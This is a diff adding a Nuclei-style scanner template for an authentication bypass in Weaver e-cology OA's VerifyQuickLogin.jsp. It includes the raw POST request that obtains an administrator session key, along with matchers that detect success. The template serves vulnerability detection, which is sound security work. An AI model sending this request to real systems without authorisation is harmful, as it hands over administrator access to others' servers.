@@ -1,0 +1,37 @@
+id: ecology-verifyquicklogin-auth-bypass
+name: Weaver e-cology verifyquicklogin.jsp - Auth Bypass
+author: SleepingBag945
+severity: high
+description: There is an arbitrary administrator login vulnerability in the Panwei OA E-Cology VerifyQuickLogin.jsp file. An attacker can obtain the administrator Session by sending a special request package.
+tags:
+- ecology
+- weaver
+- oa
+- auth-bypass
+- vuln
+- nuclei
+references:
+- http://wiki.peiqi.tech/wiki/oa/%E6%B3%9B%E5%BE%AEOA/%E6%B3%9B%E5%BE%AEOA%20E-Cology%20VerifyQuickLogin.jsp%20%E4%BB%BB%E6%84%8F%E7%AE%A1%E7%90%86%E5%91%98%E7%99%BB%E5%BD%95%E6%BC%8F%E6%B4%9E.html
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /mobile/plugin/VerifyQuickLogin.jsp HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    identifier=1&language=1&ipaddress=x.x.x.x'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"sessionkey":'
+    - '"message":'
+  - type: status
+    status:
+    - 200
